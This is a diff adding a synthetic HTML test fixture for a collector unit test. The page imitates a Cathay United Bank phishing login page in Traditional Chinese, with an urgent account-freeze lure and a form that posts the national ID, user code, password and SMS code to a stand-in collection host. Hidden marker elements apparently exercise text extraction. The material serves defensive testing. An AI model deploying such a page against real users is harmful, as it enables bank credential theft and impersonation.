@@ -1,0 +1,52 @@
+<!doctype html>
+<!-- Synthetic test page for tests/unit/collector.test.mjs: imitates a bank phishing login. Not a real site. -->
+<html lang="zh-Hant-TW">
+<head>
+  <meta charset="utf-8">
+  <title>國泰世華銀行 | 網路銀行 帳戶安全驗證</title>
+  <meta property="og:site_name" content="國泰世華銀行">
+  <meta property="og:title" content="MyB2B 網路銀行登入">
+  <meta name="application-name" content="Cathay United Bank">
+  <meta name="description" content="您的帳戶異常，請立即登入驗證身分，以免帳戶遭到凍結。">
+  <link rel="icon" href="/favicon.ico">
+  <link rel="shortcut icon" href="https://cdn.phish-assets.example/cathay/fav.png">
+  <link rel="stylesheet" href="https://cdn.phish-assets.example/css/main.css">
+  <script src="https://cdn.phish-assets.example/js/jquery.min.js"></script>
+  <style>.secret-style-text { color: red; }</style>
+</head>
+<body>
+  <header>
+    <img src="https://cdn.phish-assets.example/img/cathay-logo.png" alt="國泰世華銀行 Logo">
+    <img src="/static/banner.jpg" alt="新年優惠">
+    <nav><a href="#">首頁</a> <a href="javascript:void(0)">個人金融</a> <a href="">企業金融</a></nav>
+  </header>
+  <main>
+    <h1>網路銀行登入</h1>
+    <h2>帳戶安全驗證</h2>
+    <p>親愛的客戶您好：系統偵測到您的帳戶有異常登入，請於 24 小時內完成身分驗證，逾期帳戶將被凍結。</p>
+    <form id="login" action="https://collect.phish-backend.example/api/verify.php" method="POST">
+      <label for="uid">身分證字號</label>
+      <input id="uid" name="custId" type="text" maxlength="10" autocomplete="off" placeholder="請輸入身分證字號">
+      <label for="user">使用者代號</label>
+      <input id="user" name="userCode" type="text">
+      <label>網銀密碼 <input name="pwd" type="password" maxlength="16"></label>
+      <span id="otp-label">簡訊驗證碼</span>
+      <input name="smsCode" type="tel" inputmode="numeric" aria-labelledby="otp-label" maxlength="6">
+      <input type="hidden" name="campaign" value="abc">
+      <button type="submit">登入</button>
+    </form>
+    <noscript>請啟用 JavaScript noscript-secret-text</noscript>
+    <template><p>template-secret-text</p></template>
+    <svg><text>svg-secret-text</text></svg>
+    <div hidden>hidden-attribute-text</div>
+    <div style="display:none">display-none-text</div>
+  </main>
+  <footer>
+    <p>客服專線 0800-000-000 © 國泰世華商業銀行</p>
+    <a href="https://line.me/R/ti/p/@fake-cathay">加入 LINE 官方客服</a>
+    <a href="https://www.cathaybk.com.tw/cathaybk/">官方網站</a>
+    <a href="/privacy">隱私權政策</a>
+  </footer>
+  <script>var scriptSecretText = 'script-secret-text';</script>
+</body>
+</html>
